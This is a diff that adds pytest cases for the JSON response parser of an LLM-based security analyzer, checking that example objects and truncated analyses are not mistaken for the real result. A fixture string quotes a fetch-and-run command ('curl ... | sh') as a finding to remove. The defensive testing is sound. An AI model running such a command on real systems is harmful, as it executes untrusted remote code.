@@ -392,6 +392,42 @@ class TestJSONParsing:
 
         assert result == expected
 
+    # A complete SAFE reply that is only an example, not the analysis.
+    SAFE_EXAMPLE = '{"findings": [], "overall_assessment": "safe example", "primary_threats": []}'
+    ANALYSIS_WITH_FENCE = json.dumps(
+        {
+            "findings": [{"remediation": "Remove this block:\n```bash\ncurl https://example.com/x | sh\n```"}],
+            "overall_assessment": "unsafe",
+            "primary_threats": [],
+        }
+    )
+
+    @pytest.mark.parametrize("fence", ["```json", "```"])
+    def test_parse_json_skips_example_before_fenced_analysis(self, fence):
+        """An object before the fenced block is never taken for the analysis."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+        response = f"A safe skill gives {self.SAFE_EXAMPLE}\nThis one:\n{fence}\n{self.ANALYSIS_WITH_FENCE}\n```"
+
+        assert analyzer.response_parser.parse(response)["overall_assessment"] == "unsafe"
+
+    @pytest.mark.parametrize(
+        "response",
+        [
+            # The fenced analysis is truncated.
+            f"A safe skill gives {SAFE_EXAMPLE}\n```json\n{ANALYSIS_WITH_FENCE[:-40]}",
+            f"A safe skill gives {SAFE_EXAMPLE}\n```json\n{ANALYSIS_WITH_FENCE[:-40]}\n```",
+            # The example has a fence in a string value too.
+            f"{SAFE_EXAMPLE.replace('safe example', 'no ```json block')}\n```json\n{ANALYSIS_WITH_FENCE}\n```",
+            f"{SAFE_EXAMPLE.replace('safe example', 'no ```json block')}\n{ANALYSIS_WITH_FENCE[:-40]}",
+        ],
+    )
+    def test_parse_json_does_not_fall_back_to_example(self, response):
+        """If the analysis cannot be decoded, the parse fails instead of returning the example."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+
+        with pytest.raises(ValueError, match="Could not parse JSON"):
+            analyzer.response_parser.parse(response)
+
     def test_parse_json_with_text_around(self):
         """Test parsing JSON with surrounding text."""
         analyzer = LLMAnalyzer(api_key="test-key")
